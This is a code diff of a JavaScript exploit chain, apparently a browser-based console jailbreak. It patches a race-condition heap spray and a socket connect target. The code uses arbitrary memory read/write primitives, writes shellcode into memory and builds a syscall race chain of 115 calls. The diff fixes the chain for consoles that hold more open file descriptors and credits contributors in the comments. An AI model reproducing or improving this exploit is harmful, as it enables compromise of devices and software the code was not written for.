@@ -988,7 +988,7 @@ function run(){
                   await wr64only(F+0x18n,SHELL_UC);
                   for(var mbz=0; mbz<0x30; mbz+=8) RW.write64(MB+BigInt(mbz),0n);
                   var SADDR=RBUF+0x7d0n, logFd=-1n;
-                  // xiBryan fix: connect to a closed loopback port (127.0.0.1:1) so connect()
+                  // Fatapotamis_ fix: connect to a closed loopback port (127.0.0.1:1) so connect()
                   // fails immediately. The old target 192.168.0.111:1992 dropped SYNs on other
                   // networks, making this blocking connect() hang the page for minutes after PARKS.
                   RW.write8(SADDR,16); RW.write8(SADDR+1n,2); RW.write8(SADDR+2n,0x00); RW.write8(SADDR+3n,0x01);
@@ -1082,13 +1082,17 @@ function run(){
                       if(fsfd>=127n) break;
                     }
                     if(fillAbort || sprayCalls.length<48){ plog("X1408S-ABORT","fill last=0x"+fillLast.toString(16)+" n="+sprayCalls.length); return; }
+                    plog("X1408S-FILL","add="+fillAdd+" n="+sprayCalls.length+" last=0x"+fillLast.toString(16));
                     var delayC=0;
+                    // Some consoles hold more open fds, so fewer spray calls are built.
+                    // Wrap the index so the race chain still has 115 calls.
+                    var scN=sprayCalls.length;
                     var preCalls=sprayCalls.slice(0,1);
                     var raceCalls=[];
-                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm]);
+                    for(var dm=1; dm<18; dm++) raceCalls.push(sprayCalls[dm % scN]);
                     for(var sc=0; sc<0; sc++) raceCalls.push({num:41,args:[fd398]});
                     raceCalls.push({num:41,args:[fd398],save:rig2.F+0x08n});
-                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw]);
+                    for(var sw=18; sw<115; sw++) raceCalls.push(sprayCalls[sw % scN]);
                     var TS=PAD+0xf00n;
                     RW.write64(TS,0n); RW.write64(TS+8n,1000000n);
                     var postCalls=[];
